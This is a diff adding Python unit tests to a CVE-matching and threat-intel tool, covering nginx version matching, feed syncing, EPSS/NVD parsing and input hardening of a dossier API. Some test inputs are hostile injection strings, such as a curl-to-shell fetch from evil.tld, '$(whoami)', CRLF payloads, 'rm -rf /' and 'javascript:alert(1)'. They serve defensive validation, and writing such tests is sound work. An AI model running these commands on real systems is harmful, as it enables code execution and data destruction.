@@ -694,10 +694,20 @@ class SecurityAndEngineTests(unittest.TestCase):
             self.assertIn("CVE-2021-23017", old_ids)
             self.assertEqual(old_match["matches"][0]["match_type"], "version-match")
 
-            # Patched nginx 1.27.3 MUST NOT trigger outdated nginx CVEs
-            new_match = cve_db.match_target_cves(
+            # nginx 1.27.3 is fixed for 2021-2024 CVEs but still below CVE-2025-23419 (< 1.27.4)
+            mid_match = cve_db.match_target_cves(
                 repo,
                 server_header="nginx/1.27.3",
+                powered_by="",
+                headers={},
+                tls_info={"reachable": True, "protocol": "TLSv1.3", "weak_cipher": False},
+            )
+            self.assertEqual([m["cve_id"] for m in mid_match["matches"]], ["CVE-2025-23419"])
+
+            # Patched nginx 1.28.0 MUST NOT trigger any known curated nginx CVEs
+            new_match = cve_db.match_target_cves(
+                repo,
+                server_header="nginx/1.28.0",
                 powered_by="",
                 headers={},
                 tls_info={"reachable": True, "protocol": "TLSv1.3", "weak_cipher": False},
@@ -2335,6 +2345,265 @@ console.log('EBPF_V32_RUNTIME_OK blocks=' + cfg.blocks.length + ' edges=' + cfg.
         assert sv_span is not None
         self.assertGreater(sv_span["offset"], 1000)
         self.assertLessEqual(sv_span["offset"] + sv_span["length"], len(bytes.fromhex(parsed["raw_hex"])))
+
+    def test_curated_json_catalog_and_zero_fp_product_normalization(self) -> None:
+        cat_ver, date_rel, cves, conds = cve_db.load_curated_catalog()
+        self.assertTrue(cat_ver)
+        self.assertTrue(date_rel)
+        self.assertGreaterEqual(len(cves), 20)
+        self.assertEqual(len(cves), len(conds))
+        ids = {c["cve_id"] for c in cves}
+        for must_have in ("CVE-2023-44487", "CVE-2025-29927", "CVE-2025-24813", "CVE-2025-23419", "CVE-2024-38475"):
+            self.assertIn(must_have, ids)
+        for c in cves:
+            self.assertTrue(c.get("cvss_vector", "").startswith("CVSS:3."), f"Missing vector for {c['cve_id']}")
+
+        # Zero-FP product key separation (third-party PHP apps & WP plugins stay separate from core runtimes)
+        self.assertEqual(cve_db.normalize_product_key("phpMyAdmin", "phpMyAdmin"), "phpmyadmin")
+        self.assertEqual(cve_db.normalize_product_key("ThinkPHP", "ThinkPHP"), "thinkphp")
+        self.assertEqual(cve_db.normalize_product_key("PHPUnit", "PHPUnit"), "phpunit")
+        self.assertEqual(cve_db.normalize_product_key("PHPMailer", "PHPMailer"), "phpmailer")
+        self.assertEqual(cve_db.normalize_product_key("PHP Group", "PHP CGI"), "php")
+        self.assertEqual(cve_db.normalize_product_key("WordPress", "File Manager Plugin"), "wordpress-plugin")
+        self.assertEqual(cve_db.normalize_product_key("WordPress", "WordPress Core"), "wordpress")
+        self.assertEqual(cve_db.normalize_product_key("Apache", "Tomcat"), "tomcat")
+        self.assertEqual(cve_db.normalize_product_key("Apache", "HTTP Server"), "apache")
+
+    def test_dossier_injection_hardening_and_cwe_aware_detections(self) -> None:
+        # 1) API MUST reject malicious shell / CRLF payloads in ?domain= with 400 Bad Request
+        with tempfile.TemporaryDirectory() as tmp:
+            app = web.create_app(
+                AppConfig(
+                    mode="saas",
+                    db_path=Path(tmp) / "sec.db",
+                    scope_path=Path(tmp) / "scope.txt",
+                    reports_dir=Path(tmp) / "reports",
+                    ui_html_path=REPO_DIR / "index.html",
+                )
+            )
+            self.addCleanup(app.storage.close)
+            for bad_q in (
+                "domain=a;curl%20evil.tld|sh;#",
+                "domain=example.com%0aid",
+                "domain=$(whoami).example.com",
+                "domain=http://example.com/path",
+                "domain=singlelabel",
+            ):
+                st, _, raw = _wsgi_call(app, "GET", "/api/cves/CVE-2023-44487/dossier", query=bad_q)
+                self.assertEqual(st, 400, f"Expected 400 for {bad_q}, got {st}: {raw}")
+
+            # 2) Valid domain with dirty metadata query params is scrubbed safely
+            st_ok, _, raw_ok = _wsgi_call(
+                app,
+                "GET",
+                "/api/cves/CVE-2025-24813/dossier",
+                query="domain=app.example.com&server=Tomcat/9.0.90%0A%23injected;id",
+            )
+            self.assertEqual(st_ok, 200)
+            dos = json.loads(raw_ok)
+            self.assertEqual(dos["summary"]["target"], "app.example.com")
+            self.assertNotIn("\n", dos["summary"]["server_header"])
+            self.assertNotIn(";", dos["summary"]["server_header"])
+            # Tomcat CWE-502 deserialization profile (NOT unrelated x-middleware-subrequest)
+            self.assertIn("Deserialization", dos["summary"]["detection_profile"])
+            self.assertIn("content-range", dos["detections"]["waf"].lower())
+            self.assertNotIn("x-middleware-subrequest", dos["detections"]["suricata"])
+
+        # 3) Direct build_cve_dossier defense-in-depth + CWE-918 SSRF & CWE-89 SQLi profiles
+        ssrf_dos = cve_db.build_cve_dossier(
+            {
+                "cve_id": "CVE-2021-40438",
+                "product_key": "apache",
+                "title": "Apache mod_proxy SSRF",
+                "cwe": "CWE-918",
+                "cvss": 9.0,
+                "epss_score": 0.942,
+                "epss_percentile": 0.998,
+                "references": [
+                    {"url": "https://httpd.apache.org/security/vulnerabilities_24.html", "tags": ["Vendor Advisory"]},
+                    {"url": "javascript:alert(1)", "tags": ["Exploit"]},
+                ],
+            },
+            target="evil;rm -rf /",
+        )
+        self.assertEqual(ssrf_dos["summary"]["target"], "example.com")
+        self.assertIn("169.254.169.254", ssrf_dos["detections"]["waf"])
+        self.assertIn("EPSS", ssrf_dos["markdown_report"])
+        self.assertEqual(len(ssrf_dos["references"]), 1)
+        self.assertEqual(ssrf_dos["references"][0]["url"], "https://httpd.apache.org/security/vulnerabilities_24.html")
+
+        sqli_dos = cve_db.build_cve_dossier(
+            {"cve_id": "CVE-2026-9082", "product_key": "drupal", "title": "Drupal SQLi", "cwe": "CWE-89", "cvss": 8.8},
+            target="cms.example.org",
+        )
+        self.assertIn("SQL Injection", sqli_dos["summary"]["detection_profile"])
+        self.assertIn("union select", sqli_dos["detections"]["waf"].lower())
+        self.assertNotIn(".env", sqli_dos["detections"]["suricata"])
+
+    def test_feed_security_allowlist_zip_bomb_and_multi_feed_enrichment(self) -> None:
+        import gzip as _gzip
+
+        # 1) Feed host allowlist MUST block non-allowlisted hosts & non-443 ports
+        with self.assertRaises(ValueError):
+            cve_db._open_allowed_https("https://evil.example/kev.json")
+        with self.assertRaises(ValueError):
+            cve_db._open_allowed_https("https://www.cisa.gov:8443/kev.json")
+        with self.assertRaises(ValueError):
+            cve_db._open_allowed_https("http://www.cisa.gov/kev.json")
+
+        # 2) Anti-zip-bomb bounded gzip reader
+        class _GzipResp:
+            def __init__(self, payload: bytes) -> None:
+                self._buf = payload
+                self._off = 0
+
+            def getheader(self, name: str) -> str | None:
+                return "gzip" if name.lower() == "content-encoding" else None
+
+            def read(self, amt: int = -1) -> bytes:
+                if self._off >= len(self._buf):
+                    return b""
+                chunk = self._buf[self._off : self._off + (amt if amt > 0 else len(self._buf))]
+                self._off += len(chunk)
+                return chunk
+
+        bomb = _gzip.compress(b"A" * 200_000)
+        with self.assertRaises(ValueError):
+            cve_db._read_bounded_http_body(_GzipResp(bomb), max_raw_bytes=100_000, max_decoded_bytes=50_000)  # type: ignore[arg-type]
+
+        # 3) EPSS CSV streaming parser + NVD item parser + fault-isolated sync_all_intel
+        sample_csv = [
+            "#model_version:v2025.03.14,score_date:2026-12-20T00:00:00+0000\n",
+            "cve,epss,percentile\n",
+            "CVE-2023-44487,0.99999,0.99998\n",
+            "CVE-2025-29927,0.99705,0.99951\n",
+            "CVE-1999-0001,0.00123,0.12345\n",
+        ]
+        mver, sdate, epss_map = cve_db.parse_epss_csv_lines(sample_csv, {"CVE-2023-44487", "CVE-2025-29927"})
+        self.assertEqual(mver, "v2025.03.14")
+        self.assertTrue(sdate.startswith("2026-12-20"))
+        self.assertEqual(set(epss_map.keys()), {"CVE-2023-44487", "CVE-2025-29927"})
+        self.assertAlmostEqual(epss_map["CVE-2025-29927"][0], 0.99705)
+
+        sample_nvd_item = {
+            "cve": {
+                "id": "CVE-2026-88888",
+                "metrics": {
+                    "cvssMetricV31": [
+                        {
+                            "type": "Primary",
+                            "cvssData": {
+                                "baseScore": 9.8,
+                                "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+                            },
+                        }
+                    ]
+                },
+                "weaknesses": [{"description": [{"lang": "en", "value": "CWE-502"}]}],
+                "configurations": [
+                    {
+                        "nodes": [
+                            {
+                                "cpeMatch": [
+                                    {"vulnerable": True, "versionEndExcluding": "10.1.35"}
+                                ]
+                            }
+                        ]
+                    }
+                ],
+                "references": [
+                    {"url": "javascript:alert(1)", "tags": ["Exploit"]},
+                    {"url": "https://vendor.example/advisory/1", "tags": ["Vendor Advisory", "Patch"]},
+                ],
+            }
+        }
+        parsed_nvd = cve_db.parse_nvd_cve_item(sample_nvd_item)
+        self.assertIsNotNone(parsed_nvd)
+        assert parsed_nvd is not None
+        self.assertEqual(parsed_nvd["cvss"], 9.8)
+        self.assertEqual(parsed_nvd["cwe"], "CWE-502")
+        self.assertEqual(parsed_nvd["affected_lt"], "10.1.35")
+        self.assertEqual(len(parsed_nvd["references"]), 1)
+        self.assertEqual(parsed_nvd["references"][0]["url"], "https://vendor.example/advisory/1")
+
+        # 4) Full SQLite multi-feed merge, sanity threshold enforcement, and EPSS sort
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = storage.Storage(Path(tmp) / "intel.db")
+            self.addCleanup(repo.close)
+            cve_db.ensure_seeded(repo)
+
+            # Sanity check blocks empty/tiny feed when min_records=100
+            with patch.object(cve_db, "_fetch_https_json", return_value={"catalogVersion": "bad", "vulnerabilities": []}):
+                with self.assertRaises(ValueError):
+                    cve_db.sync_cisa_kev(repo, min_records=100)
+
+            fake_kev = {
+                "catalogVersion": "2026.12.21",
+                "dateReleased": "2026-12-21T00:00:00Z",
+                "vulnerabilities": [
+                    {
+                        "cveID": "CVE-2026-88888",
+                        "vendorProject": "Apache",
+                        "product": "Tomcat",
+                        "vulnerabilityName": "Test Deserialization KEV",
+                        "shortDescription": "Test description.",
+                        "requiredAction": "Upgrade Tomcat.",
+                        "dueDate": "2027-01-10",
+                        "knownRansomwareCampaignUse": "Known",
+                        "cwes": [],
+                    }
+                ],
+            }
+            fake_nvd_page = {
+                "format": "NVD_CVE",
+                "totalResults": 1,
+                "timestamp": "2026-12-21T12:00:00.000",
+                "vulnerabilities": [sample_nvd_item],
+            }
+
+            def _mock_fetch(url: str, **kwargs: object) -> dict[str, object]:
+                if "cisa.gov" in url:
+                    return fake_kev
+                if "nvd.nist.gov" in url:
+                    return fake_nvd_page
+                raise AssertionError(f"Unexpected URL {url}")
+
+            with (
+                patch.object(cve_db, "_fetch_https_json", side_effect=_mock_fetch),
+                patch.object(
+                    cve_db,
+                    "_fetch_epss_csv_matches",
+                    return_value=("v2025.03.14", "2026-12-20", {"CVE-2026-88888": (0.915, 0.996), "CVE-2023-44487": (0.9999, 0.9999)}),
+                ),
+            ):
+                res = cve_db.sync_all_intel(repo, min_kev_records=1)
+            self.assertEqual(res["status"], "ok")
+            self.assertEqual(res["epss"]["status"], "ok")
+            self.assertEqual(res["nvd"]["status"], "ok")
+            enriched = repo.get_cve("CVE-2026-88888")
+            self.assertIsNotNone(enriched)
+            assert enriched is not None
+            self.assertEqual(enriched["cvss"], 9.8)
+            self.assertEqual(enriched["cwe"], "CWE-502")
+            self.assertAlmostEqual(enriched["epss_score"], 0.915)
+            self.assertEqual(len(enriched["references"]), 1)
+
+            by_epss = repo.query_cves(sort="epss", limit=5)
+            self.assertEqual(by_epss[0]["cve_id"], "CVE-2023-44487")
+            self.assertEqual(by_epss[1]["cve_id"], "CVE-2026-88888")
+
+            # Fault isolation: simulated NVD outage must NOT break sync_all_intel
+            with (
+                patch.object(cve_db, "_fetch_https_json", side_effect=lambda u, **kw: fake_kev if "cisa.gov" in u else (_ for _ in ()).throw(TimeoutError("NVD down"))),
+                patch.object(cve_db, "_fetch_epss_csv_matches", return_value=("v2025.03.14", "2026-12-20", {"CVE-2026-88888": (0.915, 0.996)})),
+            ):
+                partial = cve_db.sync_all_intel(repo, min_kev_records=1)
+            self.assertEqual(partial["status"], "ok")
+            self.assertEqual(partial["nvd"]["status"], "error")
+            # Previously enriched CVSS/references remain intact!
+            still_there = repo.get_cve("CVE-2026-88888")
+            assert still_there is not None
+            self.assertEqual(still_there["cvss"], 9.8)
 
 
 if __name__ == "__main__":
